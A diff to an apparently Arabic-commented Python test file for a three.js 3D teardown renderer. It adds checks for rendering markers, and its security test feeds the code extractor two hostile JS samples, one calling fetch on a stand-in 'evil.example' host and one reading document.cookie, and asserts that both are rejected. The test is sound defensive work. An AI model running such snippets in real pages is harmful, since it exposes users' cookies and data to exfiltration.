@@ -1268,7 +1268,7 @@ tags: [عروض, شعر, HTML]
         self.assertTrue(safety["safe"])
         self.assertEqual(safety["warnings"], [])
 
-        # 3) اختبار إخراج النموذج الحي (محرك رباعي الأشواط ثلاثي الأبعاد بالعربية)
+        # 3) اختبار إخراج النموذج الحي (محرك V8 فوتوواقعي ثلاثي الأبعاد عبر TEARDOWN_BUILD + PMREM + Section Cut)
         html_demo = simat_engine.render_sima_html(
             td_sima,
             td_sima["demo_sample"],
@@ -1278,13 +1278,49 @@ tags: [عروض, شعر, HTML]
         self.assertIn('lang="ar" dir="rtl"', html_demo)
         self.assertIn('<script src="/static/js/three.min.js"></script>', html_demo)
         self.assertNotIn("https://", html_demo)
-        for ar_ui in ("مقياس التفكيك", "قطاع شفاف", "أشعة سينية", "جولة تلقائية", "القراءات اللحظية الحية", "الأنظمة والأجزاء الفرعية"):
+        for ar_ui in (
+            "مقياس التفكيك",
+            "مشرط القطع المقطعي",
+            "قطاع شفاف",
+            "أشعة سينية",
+            "جولة تلقائية",
+            "القراءات اللحظية الحية",
+            "الأنظمة والأجزاء الفرعية",
+        ):
             self.assertIn(ar_ui, html_demo)
-        m_spec = _re.search(r'<script type="application/json" id="teardown-spec">(.*?)</script>', html_demo, flags=_re.DOTALL)
-        self.assertIsNotNone(m_spec)
-        spec_obj = _json.loads(m_spec.group(1))
-        self.assertGreaterEqual(len(spec_obj.get("subsystems") or []), 4)
-        self.assertGreaterEqual(len(spec_obj.get("parts") or []), 20)
+        for studio_marker in (
+            "PMREMGenerator",
+            "localClippingEnabled = true",
+            "MeshPhysicalMaterial",
+            "makeHelicalGearGeo",
+            "makeHelixSpringGeo",
+            "makeTaperedTubeGeo",
+            "window.TEARDOWN_BUILD",
+        ):
+            self.assertIn(studio_marker, html_demo)
+        m_build = _re.search(r'<script id="teardown-custom-build">(.*?)</script>', html_demo, flags=_re.DOTALL)
+        self.assertIsNotNone(m_build)
+        self.assertIn("Cross-Plane V8", m_build.group(1))
+        self.assertIn("G.helix", m_build.group(1))
+        self.assertIn("G.gear", m_build.group(1))
+
+        # 3b) اختبار استخلاص TEARDOWN_BUILD محاط بأسوار ```js ورفض الكود الخبيث تلقائيًا
+        fenced_js = (
+            'إليك مجسّم النحلة المنحوت ثلاثي الأبعاد:\n```javascript\n'
+            'window.TEARDOWN_BUILD = function(THREE, kit) {\n'
+            '  var g = kit.sub("body", { name_ar: "جسم النحلة", explode: [0,0,0] });\n'
+            '  kit.add(g, kit.G.lathe([[0.01,0],[0.5,0.4],[0.01,0.9]], 32), kit.M.chitinGold);\n'
+            '  return { meta: { title: "نحلة 3D منحوتة" }, gauges: [], update: function(){ return {}; } };\n'
+            '};\n```'
+        )
+        html_bee_3d = simat_engine.render_sima_html(td_sima, fenced_js, title="نحلة 3D")
+        self.assertIn("نحلة 3D منحوتة", html_bee_3d)
+        self.assertIn("kit.M.chitinGold", html_bee_3d)
+        # الكود الذي يحاول استدعاء fetch أو document.cookie يُرفض أمنيًا ولا يُحقن
+        evil_js = 'window.TEARDOWN_BUILD = function(){ fetch("https://evil.example/x"); return {}; };'
+        self.assertEqual(simat_engine._extract_teardown_build_js(evil_js), "")
+        evil_cookie = 'window.TEARDOWN_BUILD = function(){ return document.cookie; };'
+        self.assertEqual(simat_engine._extract_teardown_build_js(evil_cookie), "")
 
         # 4) اختبار استخلاص JSON محاط بأسوار كود ونص عربي وفواصل زائدة من النموذج
         fenced_llm = (
